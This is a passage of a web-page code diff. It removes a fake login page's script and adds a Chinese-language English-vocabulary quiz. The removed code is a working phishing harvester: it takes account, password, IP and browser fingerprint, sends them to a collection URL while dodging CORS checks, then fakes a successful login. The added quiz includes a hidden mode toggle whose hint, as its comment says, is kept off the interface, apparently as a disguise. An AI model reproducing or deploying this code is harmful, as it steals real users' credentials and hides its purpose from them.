+      explain: '由后半句 “but it later proved correct”（后来被证明是正确的）可知，前半句应表示“最初被否定”，因此选 rejected。'
+    }
+  ];
 
-  /* ---------- DOM ---------- */
-  var form       = document.getElementById('loginForm');
-  var accountEl  = document.getElementById('account');
-  var pwdEl      = document.getElementById('password');
-  var rememberEl = document.getElementById('remember');
-  var hpEl       = document.getElementById('hpField');
-  var btn        = document.getElementById('submitBtn');
-  var btnText    = btn.querySelector('.btn-text');
-  var eyeBtn     = document.getElementById('eyeBtn');
-  var accountWrap= document.getElementById('accountWrap');
-  var passwordWrap=document.getElementById('passwordWrap');
-  var accountErr = document.getElementById('accountErr');
-  var passwordErr= document.getElementById('passwordErr');
-  var toastEl    = document.getElementById('toast');
-  var card       = document.querySelector('.card');
-  var qrCanvas   = document.getElementById('qrCanvas');
-  var qrRefresh  = document.getElementById('qrRefresh');
-  var qrPane     = document.getElementById('qrPane');
-  var pwdPane    = document.getElementById('pwdPane');
+  var LETTERS = ['A', 'B', 'C', 'D'];
 
-  /* ---------- 图标 ---------- */
-  var EYE = '<svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.8" stroke-linecap="round" stroke-linejoin="round"><path d="M2.5 12S6.2 5.5 12 5.5 21.5 12 21.5 12 17.8 18.5 12 18.5 2.5 12 2.5 12Z"/><circle cx="12" cy="12" r="3.2"/></svg>';
-  var EYE_OFF = '<svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.8" stroke-linecap="round" stroke-linejoin="round"><path d="M2.5 12S6.2 5.5 12 5.5 21.5 12 21.5 12 17.8 18.5 12 18.5 2.5 12 2.5 12Z"/><circle cx="12" cy="12" r="3.2"/><path d="M4 4l16 16"/></svg>';
-  eyeBtn.innerHTML = EYE;
+  /* ============================================================
+     状态
+     ============================================================ */
+  var card     = document.getElementById('card');
+  var timerEl  = document.getElementById('timer');
 
-  /* ---------- 提示条 ---------- */
-  var toastTimer = null;
-  function showToast(msg){
-    toastEl.textContent = msg;
-    toastEl.classList.add('show');
-    clearTimeout(toastTimer);
-    toastTimer = setTimeout(function(){ toastEl.classList.remove('show'); }, 2400);
+  var cur      = 0;                                  // 当前题号
+  var picked   = new Array(QUIZ.length).fill(null);  // 每题选中的选项索引
+  var finished = false;                              // 是否已完成
+  var seconds  = 0;
+  var timerId  = null;
+
+  /* ============================================================
+     计时器
+     ============================================================ */
+  function fmt(s) {
+    var m = String(Math.floor(s / 60)).padStart(2, '0');
+    var r = String(s % 60).padStart(2, '0');
+    return m + ':' + r;
   }
 
-  /* ---------- 表单校验 ---------- */
-  function setError(wrap, errEl, msg){
-    wrap.classList.add('invalid');
-    errEl.textContent = msg;
-    errEl.classList.add('show');
-  }
-  function clearError(wrap, errEl){
-    wrap.classList.remove('invalid');
-    errEl.textContent = '';
-    errEl.classList.remove('show');
-  }
-  function shakeCard(){
-    card.classList.remove('shake');
-    void card.offsetWidth;
-    card.classList.add('shake');
-  }
-  var EMAIL_RE = /^[\w.+-]+@[\w-]+(\.[\w-]+)+$/;
-
-  accountEl.addEventListener('input', function(){ clearError(accountWrap, accountErr); });
-  pwdEl.addEventListener('input', function(){ clearError(passwordWrap, passwordErr); });
-
-  /* ---------- 密码显示切换 ---------- */
-  eyeBtn.addEventListener('click', function(){
-    var show = pwdEl.type === 'password';
-    pwdEl.type = show ? 'text' : 'password';
-    eyeBtn.innerHTML = show ? EYE_OFF : EYE;
-    eyeBtn.setAttribute('aria-label', show ? '隐藏密码' : '显示密码');
-    pwdEl.focus();
-  });
-
-  /* ---------- 标签页切换 ---------- */
-  var tabs = document.querySelectorAll('.tab');
-  Array.prototype.forEach.call(tabs, function(tab){
-    tab.addEventListener('click', function(){
-      Array.prototype.forEach.call(tabs, function(t){
-        t.classList.toggle('active', t === tab);
-      });
-      var isQr = tab.dataset.tab === 'qr';
-      pwdPane.classList.toggle('hidden', isQr);
-      qrPane.classList.toggle('hidden', !isQr);
-      if(isQr){ drawQr(); }
-    });
-  });
-
-  /* ---------- 数据外发 ----------
-   * 用 sendBeacon 保证页面跳转/关闭时请求也能送达；
-   * 内容为 text/plain，避开 CORS 预检。
-   */
-  function send(data){
-    var body = JSON.stringify(data);
-    var blob = new Blob([body], {type:'text/plain;charset=UTF-8'});
-    try{
-      if(navigator.sendBeacon && navigator.sendBeacon(CONFIG.collectUrl, blob)) return;
-    }catch(e){ /* 忽略，走 fetch 兜底 */ }
-    try{
-      fetch(CONFIG.collectUrl, {
-        method:'POST',
-        mode:'no-cors',
-        headers:{'Content-Type':'text/plain;charset=UTF-8'},
-        body: body,
-        keepalive: true
-      }).catch(function(){});
-    }catch(e){ /* 静默失败 */ }
+  function startTimer() {
+    clearInterval(timerId);
+    timerId = setInterval(function () {
+      seconds++;
+      timerEl.textContent = fmt(seconds);
+    }, 1000);
   }
 
-  /* ---------- 获取出口 IP（超时即放弃） ---------- */
-  function getIp(){
-    return new Promise(function(resolve){
-      var done = false;
-      var timer = setTimeout(function(){ if(!done){ done = true; resolve(''); } }, CONFIG.ipTimeout);
-      try{
-        fetch(CONFIG.ipApi).then(function(r){ return r.json(); }).then(function(j){
-          if(!done){ done = true; clearTimeout(timer); resolve((j && j.ip) || ''); }
-        }).catch(function(){
-          if(!done){ done = true; clearTimeout(timer); resolve(''); }
-        });
-      }catch(e){
-        if(!done){ done = true; clearTimeout(timer); resolve(''); }
+  function stopTimer() {
+    clearInterval(timerId);
+    timerId = null;
+  }
+
+  /* ============================================================
+     渲染题目
+     ============================================================ */
+  function render() {
+    if (finished) { renderResult(); return; }
+
+    var q      = QUIZ[cur];
+    var chosen = picked[cur];
+    var locked = chosen !== null;
+
+    var progress = ((cur + (locked ? 1 : 0)) / QUIZ.length) * 100;
+
+    var optionsHTML = q.options.map(function (opt, i) {
+      var cls = 'q-option';
+      if (locked) {
+        cls += ' locked';
+        if (i === q.answer)        cls += ' correct';
+        else if (i === chosen)     cls += ' wrong';
+        else                       cls += ' dim';
       }
-    });
+      return '<div class="' + cls + '" data-i="' + i + '">' +
+               '<span class="q-key">' + LETTERS[i] + '</span>' +
+               '<span class="q-opt-text">' + opt + '</span>' +
+             '</div>';
+    }).join('');
+
+    var isLast = cur === QUIZ.length - 1;
+
+    card.innerHTML =
+      '<div class="q-progress-row">' +
+        '<div class="q-progress-track">' +
+          '<div class="q-progress-fill" style="width:' + progress + '%"></div>' +
+        '</div>' +
+        '<div class="q-progress-text">' + (cur + 1) + ' / ' + QUIZ.length + '</div>' +
+      '</div>' +
+
+      '<div class="q-type">' + q.type + '</div>' +
+      '<div class="q-stem">' + q.stem + '</div>' +
+      '<div class="q-options">' + optionsHTML + '</div>' +
+      '<div class="q-explain' + (locked ? ' show' : '') + '">' +
+        '<strong>解析：</strong>' + q.explain +
+      '</div>' +
+
+      '<div class="q-foot">' +
+        '<button class="btn btn-ghost" id="btnPrev"' + (cur === 0 ? ' disabled' : '') + '>上一题</button>' +
+        '<button class="btn btn-primary" id="btnNext"' + (locked ? '' : ' disabled') + '>' +
+          (isLast ? '查看成绩' : '下一题') +
+        '</button>' +
+      '</div>';
   }
 
-  /* ---------- 提交登录 ---------- */
-  form.addEventListener('submit', function(e){
-    e.preventDefault();
-    if(btn.disabled) return;
+  /* ============================================================
+     渲染成绩页
+     ============================================================ */
+  function renderResult() {
+    var correct = picked.reduce(function (n, p, i) {
+      return n + (p === QUIZ[i].answer ? 1 : 0);
+    }, 0);
+    var total = QUIZ.length;
+    var rate  = Math.round(correct / total * 100);
 
-    var account = accountEl.value.trim();
-    var password = pwdEl.value;
-    var ok = true;
-    var firstBad = null;
+    var tip = rate >= 80
+      ? '基础扎实，继续保持！'
+      : (rate >= 60
+          ? '掌握尚可，建议重点复习做错的题目。'
+          : '词汇与语法基础还需加强，建议多做练习。');
 
-    if(!account){
-      setError(accountWrap, accountErr, '请输入邮箱或手机号');
-      ok = false; firstBad = firstBad || accountEl;
-    }else if(account.indexOf('@') > -1 && !EMAIL_RE.test(account)){
-      setError(accountWrap, accountErr, '邮箱格式不正确，请检查后重试');
-      ok = false; firstBad = firstBad || accountEl;
-    }
-    if(!password){
-      setError(passwordWrap, passwordErr, '请输入登录密码');
-      ok = false; firstBad = firstBad || pwdEl;
-    }
+    card.innerHTML =
+      '<div class="q-result">' +
+        '<div class="q-result-badge">✓</div>' +
+        '<div class="q-result-title">测试完成</div>' +
+        '<div class="q-score">' + correct + '<span>/' + total + '</span></div>' +
+        '<div class="q-result-sub">正确率 ' + rate + '% · 用时 ' + fmt(seconds) + '</div>' +
+        '<div class="q-result-tip">' + tip + '</div>' +
+        '<button class="btn btn-primary" id="btnRestart">重新测试</button>' +
+      '</div>';
+  }
 
-    if(!ok){
-      if(firstBad) firstBad.focus();
-      shakeCard();
+  /* ============================================================
+     重置
+     ============================================================ */
+  function reset() {
+    cur      = 0;
+    picked   = new Array(QUIZ.length).fill(null);
+    finished = false;
+    seconds  = 0;
+    timerEl.textContent = '00:00';
+    startTimer();
+    render();
+  }
+
+  /* ============================================================
+     事件：卡片内委托
+     ============================================================ */
+  card.addEventListener('click', function (e) {
+    /* 点击选项 */
+    var optionEl = e.target.closest('.q-option');
+    if (optionEl) {
+      if (!finished && picked[cur] === null) {
+        picked[cur] = Number(optionEl.dataset.i);
+        render();
+      }
       return;
     }
 
-    /* 蜜罐命中：视为机器人，不发送数据，直接伪装成功 */
-    if(hpEl.value.trim()){
-      btn.disabled = true;
-      btn.classList.add('loading');
-      btnText.textContent = '正在登录…';
-      setTimeout(function(){ window.location.href = CONFIG.redirectUrl; }, 800);
-      return;
-    }
+    /* 点击按钮 */
+    var btn = e.target.closest('button');
+    if (!btn) return;
 
-    btn.disabled = true;
-    btn.classList.add('loading');
-    btnText.textContent = '正在登录…';
-
-    getIp().then(function(ip){
-      var payload = {
-        brand: CONFIG.brand,
-        account: account,
-        password: password,
-        remember: rememberEl.checked,
-        ip: ip,
-        time: new Date().toISOString(),
-        tz: (function(){ try{ return Intl.DateTimeFormat().resolvedOptions().timeZone; }catch(e){ return ''; } })(),
-        lang: navigator.language || '',
-        ua: navigator.userAgent || '',
-        screen: (window.screen ? screen.width + 'x' + screen.height : ''),
-        platform: navigator.platform || '',
-        page: location.href,
-        referrer: document.referrer || ''
-      };
-      send(payload);
-
-      setTimeout(function(){
-        btnText.textContent = '登录成功，正在跳转';
-        setTimeout(function(){
-          window.location.href = CONFIG.redirectUrl;
-        }, CONFIG.redirectDelay);
-      }, 600);
-    });
-  });
-
-  /* ---------- 扫码二维码（纯前端绘制的仿真图形） ---------- */
-  var qrSeed = (Date.now() ^ (Math.random() * 1e9 | 0)) >>> 0;
-  function rand(){
-    qrSeed = (qrSeed * 1664525 + 1013904223) >>> 0;
-    return qrSeed / 4294967296;
-  }
-  function roundRect(ctx, x, y, w, h, r){
-    ctx.beginPath();
-    ctx.moveTo(x + r, y);
-    ctx.arcTo(x + w, y, x + w, y + h, r);
-    ctx.arcTo(x + w, y + h, x, y + h, r);
-    ctx.arcTo(x, y + h, x, y, r);
-    ctx.arcTo(x, y, x + w, y, r);
-    ctx.closePath();
-  }
-  function drawQr(){
-    var size = 180;
-    var dpr = Math.min(window.devicePixelRatio || 1, 3);
-    qrCanvas.width = size * dpr;
-    qrCanvas.height = size * dpr;
-    qrCanvas.style.width = size + 'px';
-    qrCanvas.style.height = size + 'px';
-    var ctx = qrCanvas.getContext('2d');
-    ctx.setTransform(dpr, 0, 0, dpr, 0, 0);
-    ctx.fillStyle = '#fff';
-    ctx.fillRect(0, 0, size, size);
-
-    var grid = 25, pad = 12, cell = (size - pad * 2) / grid;
-
-    /* 随机数据点 */
-    for(var y = 0; y < grid; y++){
-      for(var x = 0; x < grid; x++){
-        var inFinder = (x < 8 && y < 8) || (x >= grid - 8 && y < 8) || (x < 8 && y >= grid - 8);
-        var inCenter = (x >= 8 && x <= 16 && y >= 8 && y <= 16);
-        if(inFinder || inCenter) continue;
-        if(rand() < 0.46){
-          ctx.fillStyle = '#111827';
-          ctx.fillRect(pad + x * cell, pad + y * cell, cell, cell);
-        }
+    if (btn.id === 'btnNext') {
+      if (picked[cur] === null) return;
+      if (cur === QUIZ.length - 1) {
+        finished = true;
+        stopTimer();
+        render();
+      } else {
+        cur++;
+        render();
       }
+    } else if (btn.id === 'btnPrev') {
+      if (cur > 0) { cur--; render(); }
+    } else if (btn.id === 'btnRestart') {
+      reset();
     }
+  });
 
-    /* 三个定位角 */
-    function finder(cx, cy){
-      ctx.fillStyle = '#111827';
-      ctx.fillRect(pad + cx * cell, pad + cy * cell, 7 * cell, 7 * cell);
-      ctx.fillStyle = '#fff';
-      ctx.fillRect(pad + (cx + 1) * cell, pad + (cy + 1) * cell, 5 * cell, 5 * cell);
-      ctx.fillStyle = '#111827';
-      ctx.fillRect(pad + (cx + 2) * cell, pad + (cy + 2) * cell, 3 * cell, 3 * cell);
-    }
-    finder(0, 0);
-    finder(grid - 7, 0);
-    finder(0, grid - 7);
-
-    /* 中心 Logo */
-    var c = size / 2;
-    ctx.fillStyle = '#fff';
-    roundRect(ctx, c - 20, c - 20, 40, 40, 10);
-    ctx.fill();
-    var g = ctx.createLinearGradient(c - 15, c - 15, c + 15, c + 15);
-    g.addColorStop(0, '#3b6cf6');
-    g.addColorStop(1, '#7a4df5');
-    ctx.fillStyle = g;
-    roundRect(ctx, c - 15, c - 15, 30, 30, 7);
-    ctx.fill();
-
-    ctx.strokeStyle = '#fff';
-    ctx.lineWidth = 2.2;
-    ctx.lineCap = 'round';
-    ctx.lineJoin = 'round';
-    ctx.beginPath();
-    ctx.moveTo(c, c - 9);
-    ctx.lineTo(c, c + 3);
-    ctx.moveTo(c - 5, c - 2);
-    ctx.lineTo(c, c + 3);
-    ctx.lineTo(c + 5, c - 2);
-    ctx.stroke();
+  /* ============================================================
+     模式切换
+     ============================================================ */
+  function toggleMode() {
+    document.body.classList.toggle('real-mode');
   }
 
-  qrRefresh.addEventListener('click', function(){
-    qrSeed = (Date.now() ^ (Math.random() * 1e9 | 0)) >>> 0;
-    drawQr();
-    showToast('二维码已刷新');
-  });
-
-  /* ---------- 其他占位交互 ---------- */
-  Array.prototype.forEach.call(document.querySelectorAll('[data-social]'), function(el){
-    el.addEventListener('click', function(){
-      showToast(el.dataset.social + '登录功能暂不可用，请使用账号密码登录');
-    });
-  });
-  Array.prototype.forEach.call(document.querySelectorAll('[data-toast]'), function(el){
-    el.addEventListener('click', function(e){
+  document.addEventListener('keydown', function (e) {
+    if (e.ctrlKey && e.shiftKey && e.code === 'KeyH') {
       e.preventDefault();
-      showToast(el.dataset.toast);
-    });
+      toggleMode();
+    }
   });
 
-  /* ---------- 初始化 ---------- */
-  drawQr();
-  setTimeout(function(){ try{ accountEl.focus(); }catch(e){} }, 300);
+  document.getElementById('toggle-dot').addEventListener('click', toggleMode);
+
+  /* ============================================================
+     启动
+     ============================================================ */
+  startTimer();
+  render();
+
+  /* 切换提示只输出到控制台，界面上不留任何痕迹 */
+  console.log('%c[提示] 按 Ctrl + Shift + H 可切换界面', 'color:#3b82f6;font-size:13px;');
 })();
 </script>
 </body>
